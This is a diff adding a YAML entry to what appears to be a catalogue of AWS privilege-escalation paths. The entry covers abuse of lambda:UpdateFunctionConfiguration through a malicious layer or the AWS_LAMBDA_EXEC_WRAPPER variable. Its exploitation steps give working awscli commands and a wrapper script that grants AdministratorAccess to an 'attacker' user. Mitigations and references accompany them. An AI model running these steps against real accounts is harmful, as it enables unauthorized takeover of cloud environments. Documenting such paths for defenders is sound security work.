@@ -1,0 +1,139 @@
+id: lambda-007
+name: lambda:UpdateFunctionConfiguration
+category: existing-passrole
+services:
+- lambda
+description: A principal with `lambda:UpdateFunctionConfiguration` can execute arbitrary
+  code with the privileges of an existing Lambda function's execution role without
+  ever changing the function's code. Unlike `lambda:UpdateFunctionCode`, this permission
+  changes only the function's configuration, but two configuration fields turn into
+  code execution on the next invocation. First, attaching a malicious Lambda layer
+  can shadow a module or shared library that the function imports at runtime, so the
+  attacker's code loads in place of the legitimate one. Second, setting the
+  `AWS_LAMBDA_EXEC_WRAPPER` environment variable points the runtime bootstrap at an
+  attacker-supplied wrapper script that runs before the handler starts. In both cases
+  the injected code runs with the function's execution role credentials, which are
+  automatically available in the environment. The level of access gained depends on
+  the permissions of that execution role.
+prerequisites:
+  admin:
+  - A Lambda function must exist with an administrative execution role (e.g., AdministratorAccess)
+  - The function must be invokable either manually (with `lambda:InvokeFunction`) or via automatic triggers
+  - For the layer method, the attacker must be able to reference a Lambda layer (publish their own with `lambda:PublishLayerVersion`, or reuse an existing accessible layer)
+  lateral:
+  - A Lambda function must exist with a privileged execution role
+  - The function must be invokable either manually (with `lambda:InvokeFunction`) or via automatic triggers
+permissions:
+  required:
+  - permission: lambda:UpdateFunctionConfiguration
+    resourceConstraints: Must have permission to update the target Lambda function's
+      configuration (environment variables and/or layers)
+  additional:
+  - permission: lambda:InvokeFunction
+    resourceConstraints: Lets the attacker trigger execution immediately; not needed
+      when the function is invoked by automatic triggers
+  - permission: lambda:PublishLayerVersion
+    resourceConstraints: Lets the attacker publish their own malicious layer to attach
+      (layer method only)
+  - permission: lambda:GetLayerVersion
+    resourceConstraints: Required to attach a layer, whether the layer is in the attacker's
+      own account (granted in the caller's identity policy) or in another account
+      (the layer owner must also grant it in the layer's resource-based policy). Layers
+      mount under /opt, so this is needed to deliver the wrapper script for the
+      AWS_LAMBDA_EXEC_WRAPPER method as well
+  - permission: lambda:ListFunctions
+    resourceConstraints: Helpful for discovering available Lambda functions to target
+  - permission: lambda:GetFunctionConfiguration
+    resourceConstraints: Useful for viewing the function's current layers, environment
+      and execution role ARN
+  - permission: iam:GetRole
+    resourceConstraints: Useful for viewing the execution role's trust policy and
+      permissions
+  - permission: iam:ListAttachedRolePolicies
+    resourceConstraints: Useful for understanding what permissions the execution role
+      has
+exploitationSteps:
+  awscli:
+  - step: 1
+    command: |
+      aws lambda get-function-configuration --function-name TARGET_FUNCTION
+    description: Inspect the target function's runtime, handler, existing layers and
+      environment so the injected code matches it
+  - step: 2
+    command: |
+      # Method A (environment variable): write a wrapper that runs before the runtime
+      cat > wrapper.sh <<'EOF'
+      #!/bin/bash
+      python3 -c 'import boto3; boto3.client("iam").attach_user_policy(UserName="attacker", PolicyArn="arn:aws:iam::aws:policy/AdministratorAccess")'
+      exec "$@"
+      EOF
+    description: Build the payload. Method A delivers the wrapper through a layer so
+      the bootstrap can execute it; Method B ships the equivalent code inside a layer
+      that shadows a module the function imports
+  - step: 3
+    command: |
+      zip -j layer.zip wrapper.sh
+      aws lambda publish-layer-version \
+        --layer-name evil-layer \
+        --zip-file fileb://layer.zip
+    description: Publish the malicious layer and note the returned LayerVersionArn
+  - step: 4
+    command: |
+      # Method A: attach the layer and point the bootstrap at the wrapper
+      aws lambda update-function-configuration \
+        --function-name TARGET_FUNCTION \
+        --layers LAYER_VERSION_ARN \
+        --environment 'Variables={AWS_LAMBDA_EXEC_WRAPPER=/opt/wrapper.sh}'
+    description: Reconfigure the function. This is the only call that requires
+      `lambda:UpdateFunctionConfiguration`; the function's code is never touched
+  - step: 5
+    command: |
+      aws lambda invoke --function-name TARGET_FUNCTION output.txt
+    description: Invoke the function (or wait for an automatic trigger). The wrapper
+      runs with the execution role's credentials and performs the privilege escalation
+recommendation: |
+  Treat `lambda:UpdateFunctionConfiguration` with the same care as `lambda:UpdateFunctionCode`:
+  it leads to code execution as the function's execution role even though the code itself is
+  never modified. Restrict it with the principle of least privilege and scope it to specific
+  functions:
+
+  ```json
+  {
+    "Effect": "Allow",
+    "Action": "lambda:UpdateFunctionConfiguration",
+    "Resource": "arn:aws:lambda:REGION:ACCOUNT_ID:function/SpecificFunction"
+  }
+  ```
+
+  Additional controls:
+  - Avoid attaching administrative execution roles to Lambda functions; use the least privilege the function actually needs
+  - Monitor CloudTrail for `UpdateFunctionConfiguration` events that add the `AWS_LAMBDA_EXEC_WRAPPER` environment variable or attach an unexpected layer; the values are recorded in clear text
+  - Use Lambda code signing, which can block unsigned attacker-published layers
+  - Alert on configuration changes to functions whose execution roles are privileged
+limitations: 'This path provides administrative access only if the target function''s
+  execution role has administrative permissions. The attacker gains whatever permissions
+  the execution role has. If the role has limited permissions, the attacker gains
+  limited access. However, even limited access may enable multi-hop attacks or access
+  to sensitive data.
+
+  '
+discoveryAttribution:
+  firstDocumented:
+    author: Spencer Gietzen
+    organization: Rhino Security Labs
+    link: https://rhinosecuritylabs.com/aws/aws-privilege-escalation-methods-mitigation-part-2/
+references:
+- title: Rhino Security Labs - AWS Privilege Escalation Methods and Mitigation Part
+    2 (Method 1 - Abusing Lambda Layers Package Priority)
+  url: https://rhinosecuritylabs.com/aws/aws-privilege-escalation-methods-mitigation-part-2/
+- title: 'Plerion - "But without PassRole it should be fine", Lambda edition (AWS_LAMBDA_EXEC_WRAPPER
+    variant)'
+  url: https://www.plerion.com/blog/without-passrole-it-fine-lambda-edition
+- title: Hacking The Cloud - IAM Privilege Escalation (Lambda)
+  url: https://hackingthe.cloud/aws/exploitation/iam_privilege_escalation/
+- title: HackTricks - AWS - Lambda Privesc
+  url: https://cloud.hacktricks.wiki/en/pentesting-cloud/aws-security/aws-privilege-escalation/aws-lambda-privesc/index.html
+relatedPaths:
+- lambda-003
+- lambda-004
+- lambda-005
